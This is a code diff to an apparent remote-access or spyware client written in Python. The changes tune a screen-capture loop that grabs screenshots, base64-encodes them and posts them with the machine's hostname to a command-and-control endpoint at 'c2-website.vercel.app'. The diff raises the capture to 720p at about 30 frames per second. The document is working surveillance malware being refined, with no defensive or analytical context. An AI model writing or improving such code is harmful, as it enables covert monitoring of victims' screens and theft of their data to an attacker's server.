@@ -60,11 +60,11 @@ def get_system_info():
 def capture_screen():
     try:
         screenshot = ImageGrab.grab()
-        screenshot = screenshot.resize((960, 540))  # 16:9 ratio, higher res for clarity
+        screenshot = screenshot.resize((1280, 720))  # 720p for quality
         if screenshot.mode == 'RGBA':
             screenshot = screenshot.convert('RGB')
         buffer = io.BytesIO()
-        screenshot.save(buffer, format='JPEG', quality=60, optimize=True)
+        screenshot.save(buffer, format='JPEG', quality=70, optimize=True)
         img_str = base64.b64encode(buffer.getvalue()).decode()
         return img_str
     except Exception as e:
@@ -72,17 +72,23 @@ def capture_screen():
         return None
 
 def send_screenshot():
+    frame_time = 1.0 / 30  # 30 FPS
     while True:
+        start = time.time()
         try:
             screen_data = capture_screen()
             if screen_data:
                 name = socket.gethostname()
                 url = 'https://c2-website.vercel.app/screenshot'
                 data = {'name': name, 'screenshot': screen_data}
-                requests.post(url, json=data, timeout=5)
+                requests.post(url, json=data, timeout=2)
         except Exception as e:
             print(f"Screenshot send error: {e}")
-        time.sleep(0.5)
+        
+        # Maintain 30fps timing
+        elapsed = time.time() - start
+        sleep_time = max(0, frame_time - elapsed)
+        time.sleep(sleep_time)
 
 def connect():
     name = socket.gethostname()
